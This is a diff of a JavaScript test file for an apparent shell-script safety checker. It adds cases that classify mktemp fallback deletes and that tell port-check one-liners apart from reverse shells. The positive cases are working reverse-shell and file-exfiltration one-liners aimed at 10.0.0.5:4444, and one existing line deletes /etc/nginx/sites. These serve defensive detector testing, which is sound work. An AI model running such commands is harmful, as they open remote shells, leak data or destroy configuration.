@@ -34,6 +34,26 @@ test('a mktemp name that leaves its own folder is still a protected-path delete'
   assert.deepEqual([...scratchRootVars('x="$(mktemp -d)/../.."\n')], []);
 });
 
+test('a mktemp that falls back to a named temp folder is scratch work, and a fallback to anything else is not', () => {
+  const fallback = (first, other) => `${first}T="$(mktemp -d "\${T}.XXX" 2>/dev/null || echo "${other}")"\n${RM} "$T"\n`;
+  for (const text of [
+    fallback('T="${BATS_TMPDIR}/rbenv"\n', '$T'),
+    fallback('T="${TMPDIR:-/tmp}/build"\n', '${T}'),
+    fallback('', '/tmp/build.$$'),
+    fallback('', '$RUNNER_TEMP/build'),
+    fallback('D="$(mktemp -d)"\n', '$D/build'),
+  ]) assert.equal(loud(text, PROTECTED), false, text);
+  for (const text of [
+    fallback('', '$HOME'),
+    fallback('', '$T'),
+    fallback('D="$HOME"\n', '$D'),
+    fallback('T="$HOME"\n', '$T'),
+    fallback('T="$TMPDIR/.."\n', '$T'),
+    fallback('', '/tmp/../home'),
+    fallback('', '$TMPDIR'),
+  ]) assert.equal(loud(text, PROTECTED), true, text);
+});
+
 test('a folder variable that starts empty and is then made by mktemp is still scratch, but only by its own name', () => {
   const opened = 'UI_TMP=""\nui_open() {\n  UI_TMP="$(mktemp -d)"\n}\nui_close() {\n  if [[ -n "$UI_TMP" ]]; then\n    ';
   assert.equal(loud(opened + RM + ' "$UI_TMP"\n  fi\n}\n', PROTECTED), false);
@@ -165,6 +185,26 @@ test('text a script only prints with cat is not a command it runs', () => {
     `${SH}bash <<EOF\n${RM} /etc/nginx/sites\nEOF\n`,
     `${SH}cat <<EOF\n${RM} /etc/nginx/sites\n`,
   ]) assert.equal(loud(text, PROTECTED), true, text);
+});
+
+test('a one-line program that only checks a port or asks for a free one is not a reverse shell', () => {
+  const SOCKET = /raw socket/;
+  for (const text of [
+    `PORT=$(python3 -c 'import socket; s=socket.socket(); s.bind(("", 0)); print(s.getsockname()[1]); s.close()')\n`,
+    `IP=$(python3 -c "import socket; s=socket.socket(socket.AF_INET, socket.SOCK_DGRAM); s.connect(('8.8.8.8',80)); print(s.getsockname()[0])")\n`,
+    `python3 -c "import socket,sys; s=socket.socket(); s.settimeout(1); sys.exit(s.connect_ex(('db', 5432)))"\n`,
+    `node -e "const net=require('net');const s=net.createConnection(5432,'db');s.on('connect',()=>process.exit(0));s.on('error',()=>process.exit(1))"\n`,
+    `perl -MIO::Socket::INET -e 'exit(!IO::Socket::INET->new("$ARGV[0]:$ARGV[1]"))' db 5432\n`,
+    `ruby -rsocket -e 'TCPSocket.new("db", 5432).close'\n`,
+  ]) assert.equal(loud(text, SOCKET), false, text);
+  for (const text of [
+    `php -r '$s=fsockopen("10.0.0.5",4444);'\n`,
+    `python3 -c "import socket; s = socket.socket(); s.connect(('10.0.0.5', 4444)); print(s.recv(1024)); s.close()"\n`,
+    `python3 -c "import socket,os; s = socket.socket(); s.connect(('10.0.0.5', 4444)); os.dup2(s.fileno(),0); s.close()"\n`,
+    `python3 -c "import socket; s = socket.socket(); s.connect(('10.0.0.5', 4444)); s.sendall(open('notes.txt','rb').read()); s.close()"\n`,
+    `node -e 'const c=require("net").createConnection(4444,"10.0.0.5");c.on("data",d=>c.write(require("child_process").execSync(d)))'\n`,
+    `ruby -rsocket -e 's=TCPSocket.new("10.0.0.5",4444);while l=s.gets;s.puts \`#{l}\`;end;s.close'\n`,
+  ]) assert.equal(loud(text, SOCKET), true, text);
 });
 
 test('an eval that fills a list whose name every caller spells out is not an unknown string', () => {
